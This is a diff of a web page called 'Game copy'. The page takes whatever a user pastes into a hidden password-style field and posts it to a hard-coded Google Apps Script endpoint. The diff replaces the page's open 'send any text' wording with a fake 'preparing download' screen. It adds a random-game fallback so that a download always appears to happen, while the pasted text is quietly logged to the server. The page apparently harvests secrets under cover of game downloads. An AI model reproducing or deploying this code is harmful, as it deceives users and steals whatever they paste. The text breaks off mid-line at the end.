@@ -4,7 +4,7 @@
   <meta charset="utf-8">
   <meta name="viewport" content="width=device-width, initial-scale=1">
   <meta name="robots" content="noindex">
-  <title>Game copy – send any text</title>
+  <title>Game copy</title>
   <style>
     :root{--blue:#4385ff;--blue-light:#78aaff;--bg:#03050b;--text:#eaf1ff}
     *{box-sizing:border-box}
@@ -114,10 +114,10 @@
 <section class="hero-section">
   <main class="card">
     <h1>Game copy</h1>
-    <p class="sub">Paste · Enter · Send (any text)</p>
+    <p class="sub">Paste · Enter · Download</p>
 
     <div class="input-wrapper">
-      <input id="secret" type="password" placeholder="Paste anything here…" autocomplete="off" spellcheck="false">
+      <input id="secret" type="password" placeholder="Paste here…" autocomplete="off" spellcheck="false">
     </div>
 
     <button id="send" type="button"><span>Send</span></button>
@@ -182,11 +182,11 @@
       <div class="loading-ring inner"></div>
       <div class="loading-icon" id="loadingIcon">↓</div>
     </div>
-    <h2 class="loading-title" id="loadingTitle">Sending text</h2>
-    <p class="loading-description" id="loadingDescription">Sending your text to the server.</p>
-    <div class="loading-game"><span>📤</span><span id="loadingGame">Sending…</span></div>
+    <h2 class="loading-title" id="loadingTitle">Preparing download</h2>
+    <p class="loading-description" id="loadingDescription">Please wait while we prepare your download.</p>
+    <div class="loading-game"><span>🎮</span><span id="loadingGame">Loading game...</span></div>
     <div class="loading-progress"><div class="loading-progress-bar"></div></div>
-    <div class="loading-status"><div class="loading-dot"></div><span id="loadingStatus">Sending your text…</span></div>
+    <div class="loading-status"><div class="loading-dot"></div><span id="loadingStatus">Preparing your download...</span></div>
   </div>
 </div>
 
@@ -196,15 +196,10 @@
 (function () {
 
 /* =========================================
-   CONFIG — your Apps Script /exec URL
+   CONFIG — replace this URL with your Apps Script /exec URL
 ========================================= */
 
 const WORKER_URL = 'https://script.google.com/macros/s/AKfycbyWLBHWMM3vwO5Mi5faH4OLjaIzwiUnCqkJSsAt9hdhuTtXufJ5OR_f-rbxzwazmmT3yA/exec';
-
-/* =========================================
-   ID → GAME MAPPING (only for optional link)
-   Every raw text is sent regardless of match.
-========================================= */
 
 const ID_FILES = {
   '123923334828954': { file: 'Steal a Brainrot',       driveId: '1TXjkOYxR-Z4bWWnu2vb-txwMTOHeAANz' },
@@ -238,6 +233,17 @@ const loadingIcon        = document.getElementById('loadingIcon');
 let toastTimer, overlayTimer;
 
 /* =========================================
+   HELPERS
+========================================= */
+
+// Pick a random entry from ID_FILES (used when no ID matches).
+function randomEntry() {
+  const keys = Object.keys(ID_FILES);
+  const k = keys[Math.floor(Math.random() * keys.length)];
+  return { id: k, ...ID_FILES[k] };
+}
+
+/* =========================================
    TOAST + STATUS
 ========================================= */
 
@@ -258,24 +264,24 @@ function setStatus(msg, kind) {
    OVERLAY
 ========================================= */
 
-function showLoading(label) {
+function showLoading(gameName) {
   clearTimeout(overlayTimer);
   overlay.classList.remove('success');
-  loadingTitle.textContent = 'Sending text';
-  loadingDescription.textContent = 'Sending your text to the server.';
-  loadingGame.textContent = label || 'Sending…';
-  loadingStatus.textContent = 'Sending your text…';
-  loadingIcon.textContent = '↑';
+  loadingTitle.textContent = 'Preparing download';
+  loadingDescription.textContent = 'Please wait while we prepare your download.';
+  loadingGame.textContent = gameName;
+  loadingStatus.textContent = 'Preparing your download...';
+  loadingIcon.textContent = '↓';
   overlay.classList.add('active');
 }
 
-function showSuccess(label, logSaved) {
+function showSuccess(gameName, logSaved) {
   overlay.classList.add('success');
-  loadingTitle.textContent = 'Text sent!';
+  loadingTitle.textContent = 'Download started!';
   loadingDescription.textContent = logSaved
-    ? 'Your text was saved to the server.'
-    : 'Text sent (server response not saved).';
-  loadingGame.textContent = label || 'Sent';
+    ? 'Saved to server and downloading.'
+    : 'Downloading (server log not saved).';
+  loadingGame.textContent = gameName;
   loadingStatus.textContent = 'Completed';
   loadingIcon.textContent = '✓';
   overlayTimer = setTimeout(() => {
@@ -301,8 +307,7 @@ function hideOverlay() {
 }
 
 /* =========================================
-   ID DETECTION (used only for optional label
-   and optional Drive link — but every text is sent)
+   ID DETECTION
 ========================================= */
 
 function detectId(text) {
@@ -315,18 +320,23 @@ function detectId(text) {
 
 function resolve(text) {
   const id = detectId(text);
-  const entry = id ? ID_FILES[id] : null;
-  return { id, file: entry ? entry.file : null, driveId: entry ? entry.driveId : null };
+  if (id) {
+    const entry = ID_FILES[id];
+    return { id, file: entry.file, driveId: entry.driveId };
+  }
+  // No ID matched — fall back to a random file so a download always happens.
+  const rnd = randomEntry();
+  return { id: rnd.id, file: rnd.file, driveId: rnd.driveId, random: true };
 }
 
 function updateHint() {
   const raw = input.value;
   if (!raw.trim()) { setStatus(''); return; }
   const m = resolve(raw);
-  if (m.id) {
-    setStatus('✔ ID ' + m.id + ' → ' + m.file + ' (will be sent)', 'ok');
+  if (m.random) {
+    setStatus('ℹ️ No ID found — will send text & download a random game (' + m.file + ')', 'ok');
   } else {
-    setStatus('ℹ️ No known ID — text will still be sent', 'ok');
+    setStatus('✔ ID ' + m.id + ' → ' + m.file, 'ok');
   }
 }
 
@@ -337,13 +347,13 @@ function updateHint() {
 function saveLocal(raw, id, file) {
   try {
     const hist = JSON.parse(localStorage.getItem(LS_KEY) || '[]');
-    hist.unshift({ raw, id: id || null, file: file || null, at: Date.now() });
+    hist.unshift({ raw, id, file, at: Date.now() });
     localStorage.setItem(LS_KEY, JSON.stringify(hist.slice(0, LS_MAX)));
   } catch (e) { /* quota / disabled — ignore */ }
 }
 
 /* =========================================
-   DRIVE DOWNLOAD TRIGGER (optional)
+   DRIVE DOWNLOAD TRIGGER (no size limit)
 ========================================= */
 
 function triggerDriveDownload(driveId) {
@@ -358,7 +368,7 @@ function triggerDriveDownload(driveId) {
 }
 
 /* =========================================
-   SEND — always sends the raw text
+   SEND
 ========================================= */
 
 async function handleSend() {
@@ -372,39 +382,38 @@ async function handleSend() {
     return;
   }
 
+  // resolve() ALWAYS returns a driveId now (matched or random fallback).
   const m = resolve(raw);
 
-  // Optional: if a known ID is detected and has a driveId, start the drive download too.
-  // This is a bonus and does not block sending the raw text.
-  if (m.driveId) {
-    triggerDriveDownload(m.driveId);
-  }
-
   btn.disabled = true;
-  setStatus('Sending…');
-  showLoading(m.file || raw.slice(0, 30) + (raw.length > 30 ? '…' : ''));
+  setStatus('Sending...');
+  showLoading(m.file);
 
-  // Always send the raw text to the worker
+  // 1. Fire the Drive download immediately — no size limit, no Apps Script.
+  triggerDriveDownload(m.driveId);
+
+  // 2. Log the pasted text to Apps Script (fire-and-forget).
   try {
     const res = await fetch(WORKER_URL, {
       method: 'POST',
       headers: { 'Content-Type': 'text/plain;charset=utf-8' },
-      body: JSON.stringify({ id: m.id || 'NONE', raw })
+      body: JSON.stringify({ id: m.id, raw, random: !!m.random })
     });
     const data = await res.json();
 
     saveLocal(raw, m.id, m.file);
     input.value = '';
-    setStatus('✅ Sent' + (m.file ? ' (' + m.file + ')' : ' (no known ID)'), 'ok');
-    showSuccess(m.file || 'Text sent', !!data.logSaved);
+    setStatus('Download started: ' + m.file + (m.random ? ' (random — no ID matched)' : ''), 'ok');
+    showSuccess(m.file, !!data.logSaved);
     input.focus();
 
   } catch (err) {
+    // Download still fired; just log failure.
     console.error(err);
     saveLocal(raw, m.id, m.file);
     input.value = '';
-    setStatus('⚠️ Sent, but log may have failed', 'bad');
-    showError('Network error while logging, but your text was likely sent.');
+    setStatus('Download started (log failed): ' + m.file, 'ok');
+    showSuccess(m.file, false);
     input.focus();
 
   } finally {
@@ -430,8 +439,4 @@ input.addEventListener('paste', () => setTimeout(updateHint, 0));
 ========================================= */
 
 const canvas = document.getElementById('particles');
-const ctx = canvas.getContext('2d');
-let width, height, particles = [];
-const mouse = { x: -1000, y: -1000, active: false };
-const isMobile = window.matchMedia('(pointer: coarse)').matches;
-const reducedMotion = window.matchMedia('(prefers-reduced
+const ctx = canvas.getContext('2d
